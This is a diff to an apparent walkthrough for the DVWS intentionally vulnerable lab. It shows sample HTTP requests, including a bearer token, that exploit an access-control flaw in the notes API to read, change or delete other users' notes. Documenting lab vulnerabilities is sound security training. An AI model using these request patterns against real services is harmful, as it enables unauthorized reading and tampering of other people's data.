@@ -20,12 +20,27 @@ Referer: http://dvws.local/passphrasegen.html
 
 ```
 
-* If you know the note ID (e.g. 1-8) and the note name, it is possible to change the content of the note. As such it is possible for any user to change the note content of any user. E.g.
+If you know the note ID (e.g. 1-8) it is possible to read any note
 
+```
+GET /api/v2/notes/6 HTTP/1.1
+Host: dvws.local
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:102.0) Gecko/20100101 Firefox/102.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-GB,en;q=0.5
+Accept-Encoding: gzip, deflate
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiZm9vYmFyMiIsInBlcm1pc3Npb25zIjpbInVzZXI6cmVhZCIsInVzZXI6d3JpdGUiLCJ1c2VyOmFkbWluIl0sImlhdCI6MTY1OTY0ODg5OCwiZXhwIjoxNjU5ODIxNjk4LCJpc3MiOiJodHRwczovL2dpdGh1Yi5jb20vc25vb3B5c2VjdXJpdHkifQ.0qStFIfQ3WEtX_SYujlXsJQZWMqN6c1HE8FrKn_HFuQ
+Connection: close
+Referer: http://dvws.local/notes.html
 
 
 ```
-PUT /api/v2/notes/8 HTTP/1.1
+
+
+* If you know the note name, and change the content of the note, or delete it. As such it is possible for any user to change the note content of any user. E.g.
+
+```
+PUT /api/v2/notes/testnote HTTP/1.1
 Host: dvws.local
 User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:84.0) Gecko/20100101 Firefox/84.0
 Accept: application/json, text/plain, */*
